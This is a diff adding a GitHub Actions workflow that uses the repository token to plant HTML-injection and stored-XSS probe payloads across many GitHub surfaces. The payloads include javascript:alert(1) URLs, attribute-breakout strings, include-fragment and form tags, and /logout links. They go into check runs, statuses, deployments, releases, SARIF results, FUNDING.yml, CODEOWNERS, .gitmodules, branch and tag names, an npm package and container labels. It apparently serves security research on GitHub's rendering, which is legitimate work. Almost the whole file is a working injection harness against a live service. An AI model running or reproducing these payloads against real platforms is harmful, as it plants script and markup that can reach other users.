@@ -1,0 +1,175 @@
+name: h10
+on:
+  push:
+    branches: [main]
+    paths: ['.github/workflows/h10.yml']
+  workflow_dispatch:
+    inputs:
+      word:
+        description: "h10WD<b title=\"x'y\">z</b>&lt;i&gt;"
+        default: "h10WV<b title=\"x'y\">z</b>&lt;i&gt;"
+        type: string
+      pick:
+        description: 'choice'
+        type: choice
+        options:
+          - "h10WO<b title=\"x'y\">z</b>&lt;i&gt;"
+          - other
+permissions:
+  contents: write
+  checks: write
+  statuses: write
+  deployments: write
+  packages: write
+  security-events: write
+  issues: write
+jobs:
+  plant:
+    runs-on: ubuntu-latest
+    environment:
+      name: "h10JE<b title=\"x'y\">z</b>"
+      url: "javascript:alert(1)//h10JU\"x='y"
+    steps:
+      - uses: actions/checkout@v4
+      - name: api
+        env:
+          T: ${{ github.token }}
+        run: |
+          cat > /tmp/p.py <<'PY'
+          import json,os,urllib.request,urllib.error,gzip,base64,datetime
+          T=os.environ['T'];R=os.environ['GITHUB_REPOSITORY'];S=os.environ['GITHUB_SHA'];U='https://api.github.com/repos/'+R
+          out=[]
+          def N(t): return 'h10'+t+'<b title="x\'y">z</b>&lt;i&gt;'
+          def call(m,p,b=None,tag='',raw=None,ct='application/json'):
+              u=p if p.startswith('https') else U+p
+              q=urllib.request.Request(u,method=m,data=raw if raw is not None else (json.dumps(b).encode() if b is not None else None),headers={'Authorization':'Bearer '+T,'Accept':'application/vnd.github+json','Content-Type':ct,'X-GitHub-Api-Version':'2022-11-28','User-Agent':'h10'})
+              try:
+                  with urllib.request.urlopen(q) as r: s,t=r.status,r.read().decode()
+              except urllib.error.HTTPError as e: s,t=e.code,e.read().decode()
+              try: j=json.loads(t)
+              except Exception: j={}
+              msg=(json.dumps(j.get('errors') or j.get('message') or '') if isinstance(j,dict) else '')[:300]
+              out.append(f'{tag} {m} {s} id={j.get("id") if isinstance(j,dict) else ""} {msg}'); return j
+          JS='javascript:alert(1)//'
+          call('POST','/check-runs',{'name':N('CR'),'head_sha':S,'status':'completed','conclusion':'neutral','details_url':'https://example.com/h10CD?a="x=\'y<b>','external_id':N('CE'),
+            'output':{'title':N('CT'),'summary':N('CS'),'text':N('CX'),'images':[{'alt':N('CI'),'image_url':'https://github.com/about?h10CU"x=\'y','caption':N('CC')}],
+              'annotations':[{'path':'README.md','start_line':1,'end_line':1,'annotation_level':'warning','message':N('AM'),'title':N('AT'),'raw_details':N('AR')}]},
+            'actions':[{'label':'h10CA<b>z</b>','description':'h10CB<b title="x">z</b>','identifier':'h10x'}]},'check')
+          call('POST','/check-runs',{'name':'h10 js url','head_sha':S,'status':'completed','conclusion':'neutral','details_url':JS+'h10CJ'},'check-js')
+          for i,u in enumerate([JS+'h10SA','//example.com/h10SB','/logout?h10SC','https://example.com/h10SD"x=\'y<b>','data:text/html,h10SE']):
+              call('POST','/statuses/'+S,{'state':'success','target_url':u,'description':N('S'+'FGHIJ'[i]),'context':'h10st%d'%i+'<b title="x\'y">z</b>'},'status%d'%i)
+          for i,u in enumerate([JS+'h10DA','//example.com/h10DB','/logout?h10DC','https://example.com/h10DD"x=\'y<b>','data:text/html,h10DE']):
+              j=call('POST','/deployments',{'ref':S,'auto_merge':False,'required_contexts':[],'environment':'h10D'+'FGHIJ'[i]+'<b title="x\'y">z</b>','description':N('D'+'KLMNO'[i]),'payload':{'h10':N('DP')},'transient_environment':False,'production_environment':False},'dep%d'%i)
+              if j.get('id'): call('POST','/deployments/%s/statuses'%j['id'],{'state':'success','environment_url':u,'log_url':u.replace('h10D','h10L'),'description':N('D'+'QRSTU'[i]),'auto_inactive':False},'depst%d'%i)
+          j=call('POST','/releases',{'tag_name':'h10-rel','target_commitish':S,'name':N('RN'),'body':'neutral','prerelease':True,'make_latest':'false'},'release')
+          if j.get('id'):
+              from urllib.parse import quote
+              call('POST','https://uploads.github.com/repos/'+R+'/releases/%s/assets?name=h10a.txt&label=%s'%(j['id'],quote(N('AL'))),raw=b'neutral',ct='text/plain',tag='asset')
+          now=datetime.datetime.utcnow().strftime('%Y-%m-%dT%H:%M:%SZ')
+          call('POST','/dependency-graph/snapshots',{'version':0,'sha':S,'ref':'refs/heads/main','job':{'correlator':N('GC'),'id':'1','html_url':JS+'h10GJ'},'detector':{'name':N('GN'),'version':N('GV'),'url':JS+'h10GU'},'scanned':now,
+            'manifests':{N('GM'):{'name':N('GA'),'file':{'source_location':'x/h10GF<b title="x\'y">z</b>'},'metadata':{'h10':N('GK')},'resolved':{N('GR'):{'package_url':'pkg:npm/h10gp%3Cb%3Ez@1.0.0%3Cb%3E','relationship':'direct','scope':'runtime','metadata':{'h10':N('GQ')}}}}}},'snapshot')
+          sar={'version':'2.1.0','$schema':'https://json.schemastore.org/sarif-2.1.0.json','runs':[{'automationDetails':{'id':'h10QA<b title="x\'y">z</b>/'},
+            'tool':{'driver':{'name':'h10QT<b title="x\'y">z</b>','semanticVersion':'1.0.0','informationUri':JS+'h10QU','notifications':[{'id':N('QN'),'name':N('QM'),'shortDescription':{'text':N('QO')},'helpUri':JS+'h10QP'}],
+              'rules':[{'id':'h10QI<b title="x\'y">z</b>','name':N('QR'),'shortDescription':{'text':N('QS')},'fullDescription':{'text':N('QF')},'helpUri':JS+'h10QH',
+                'help':{'text':N('QX'),'markdown':'h10QK<b title="x\'y" class="js-x" data-action="click:x#y">z</b> <include-fragment src="/h10">f</include-fragment> [l]('+JS+'h10QL) ![i](/h10QQ)\n\n<details open><summary>s</summary><form action="/h10"><button>b</button></form></details>'},
+                'properties':{'tags':['security',N('QG')],'precision':'high','problem.severity':'error','security-severity':'9.0'}}]}},
+            'invocations':[{'executionSuccessful':False,'toolExecutionNotifications':[{'descriptor':{'id':N('QN')},'level':'error','message':{'text':N('QV'),'markdown':N('QW')}}]}],
+            'results':[{'ruleId':'h10QI<b title="x\'y">z</b>','ruleIndex':0,'level':'error','message':{'text':N('MA')+' [h10MB<b title="x\'y">z</b>](1) [h10MC]('+JS+'h10MD) [h10ME](https://example.com/h10MF"x=\'y)'},
+              'locations':[{'physicalLocation':{'artifactLocation':{'uri':'README.md'},'region':{'startLine':1,'startColumn':1,'endColumn':3}},'message':{'text':N('MG')}}],
+              'relatedLocations':[{'id':1,'physicalLocation':{'artifactLocation':{'uri':'README.md'},'region':{'startLine':1}},'message':{'text':N('MH')}}],
+              'codeFlows':[{'threadFlows':[{'locations':[{'location':{'physicalLocation':{'artifactLocation':{'uri':'README.md'},'region':{'startLine':1}},'message':{'text':N('MI')}}},{'location':{'physicalLocation':{'artifactLocation':{'uri':'README.md'},'region':{'startLine':1}},'message':{'text':N('MJ')}}}]}]}],
+              'partialFingerprints':{'primaryLocationLineHash':'h10a'}}]}]}
+          call('POST','/code-scanning/sarifs',{'commit_sha':S,'ref':'refs/heads/main','sarif':base64.b64encode(gzip.compress(json.dumps(sar).encode())).decode(),'tool_name':'h10'},'sarif')
+          open(os.environ['GITHUB_STEP_SUMMARY'],'a').write('```\nH10LOG\n'+'\n'.join(out)+'\n```\n')
+          PY
+          python3 /tmp/p.py
+      - name: git
+        if: always()
+        run: |
+          git config user.name antonadetest
+          git config user.email 206317552+antonadetest@users.noreply.github.com
+          mkdir -p .github/ISSUE_TEMPLATE .github/PULL_REQUEST_TEMPLATE
+          cat > .github/FUNDING.yml <<'F'
+          custom: ["https://example.com/h10FU?a=\"x='y<b>", "javascript:alert(1)//h10FJ", "/logout?h10FR", "//example.com/h10FP"]
+          F
+          cat > .github/ISSUE_TEMPLATE/config.yml <<'F'
+          blank_issues_enabled: true
+          contact_links:
+            - name: "h10TA<b title=\"x'y\">z</b>&lt;i&gt;"
+              url: "https://example.com/h10TU?a=\"x='y<b>"
+              about: "h10TB<b title=\"x'y\">z</b>&lt;i&gt;"
+            - name: h10TC
+              url: "javascript:alert(1)//h10TJ"
+              about: "h10TD js"
+            - name: h10TE
+              url: "/logout?h10TR"
+              about: "h10TF rel"
+          F
+          cat > CITATION.cff <<'F'
+          cff-version: 1.2.0
+          message: "h10FA<b title=\"x'y\">z</b>&lt;i&gt;"
+          title: "h10FT<b title=\"x'y\">z</b>&lt;i&gt;"
+          url: "javascript:alert(1)//h10FC"
+          doi: 10.5281/h10FD
+          authors:
+            - family-names: "h10FN<b title=\"x'y\">z</b>&lt;i&gt;"
+              given-names: "h10FG<b title=\"x'y\">z</b>"
+          F
+          cat > .github/CODEOWNERS <<'F'
+          h10CO<b/title="x'y">z</b>  h10CW<b/title="x'y">z</b>
+          [h10CV<b>] @antonadetest
+          F
+          printf 'neutral %s\n' "h10PT" > '.github/PULL_REQUEST_TEMPLATE/h10PN<b title="x'"'"'y">z<b>.md'
+          printf '[submodule "h10MO<b title=x>"]\n\tpath = "h10sub"\n\turl = "javascript:alert(1)//h10MU"\n[submodule "h10s2"]\n\tpath = "h10sub2"\n\turl = "https://github.com/antonadetest/l2-atk?h10MV=<b title=x>"\n' > .gitmodules
+          git add -A
+          SHA=$(git rev-parse HEAD)
+          git update-index --add --cacheinfo 160000,$SHA,h10sub
+          git update-index --add --cacheinfo 160000,$SHA,h10sub2
+          git commit -q -m 'h10 KM<b title="x">z</b> plain fixtures [skip ci]'
+          git push -q origin HEAD:main && echo "::notice::pushed main"
+          B='h10BR<b/title="x'"'"'y">z</b>&lt;i&gt;'
+          git push -q origin "HEAD:refs/heads/$B" && echo "::notice::pushed branch"
+          git tag -a 'h10TG<b/title="x'"'"'y">z</b>&lt;i&gt;' -m 'h10TM<b title="x">z</b>&lt;i&gt;' && git push -q origin --tags && echo "::notice::pushed tag"
+      - name: npm
+        if: always()
+        env:
+          NODE_AUTH_TOKEN: ${{ github.token }}
+        run: |
+          mkdir /tmp/n && cd /tmp/n
+          echo '//npm.pkg.github.com/:_authToken=${NODE_AUTH_TOKEN}' > .npmrc
+          echo '@antonadetest:registry=https://npm.pkg.github.com' >> .npmrc
+          python3 - <<'PY'
+          import json
+          def N(t): return 'h10'+t+'<b title="x\'y">z</b>&lt;i&gt;'
+          json.dump({'name':'@antonadetest/h10-pkg','version':'1.0.0','description':N('PD'),'homepage':'javascript:alert(1)//h10PH','bugs':{'url':'javascript:alert(1)//h10PB'},
+           'repository':{'type':'git','url':'https://github.com/antonadetest/l2-atk.git'},'keywords':[N('PK')],'author':{'name':N('PA'),'url':'javascript:alert(1)//h10PU'},'license':N('PL'),'main':'index.js','engines':{'node':N('PE')},'os':[N('PO')],'dependencies':{},'funding':'javascript:alert(1)//h10PF'},open('package.json','w'))
+          open('index.js','w').write('module.exports=1\n')
+          open('README.md','w').write('# h10PR\n\nh10PM<b title="x\'y" class="js-x" data-action="click:x#y">z</b> <include-fragment src="/h10">f</include-fragment> [l](javascript:alert(1)//h10PJ)\n')
+          PY
+          npm publish 2>&1 | tail -5
+      - name: container
+        if: always()
+        env:
+          T: ${{ github.token }}
+        run: |
+          echo "$T" | docker login ghcr.io -u ${{ github.actor }} --password-stdin
+          mkdir /tmp/w && cd /tmp/w && echo neutral > a.txt
+          cat > Dockerfile <<'D'
+          FROM scratch
+          COPY a.txt /a.txt
+          LABEL org.opencontainers.image.description="h10OD<b title='x'>z</b>&lt;i&gt; [l](javascript:alert(1)) <include-fragment src=/h10>f</include-fragment>"
+          LABEL org.opencontainers.image.title="h10OT<b title='x'>z</b>&lt;i&gt;"
+          LABEL org.opencontainers.image.url="javascript:alert(1)//h10OU"
+          LABEL org.opencontainers.image.documentation="javascript:alert(1)//h10OX"
+          LABEL org.opencontainers.image.licenses="h10OL<b title='x'>z</b>"
+          LABEL org.opencontainers.image.version="h10OV<b title='x'>z</b>"
+          LABEL org.opencontainers.image.source="https://github.com/antonadetest/l2-atk"
+          LABEL h10OK="h10OW<b title='x'>z</b>"
+          CMD ["/h10OC<b title=x>z</b>"]
+          D
+          docker build --provenance=false -q -t ghcr.io/antonadetest/h10-img:1 . && docker push -q ghcr.io/antonadetest/h10-img:1
+  wait:
+    runs-on: "h10RL<b title=\"x'y\">z</b>"
+    timeout-minutes: 1
+    steps:
+      - run: echo neutral
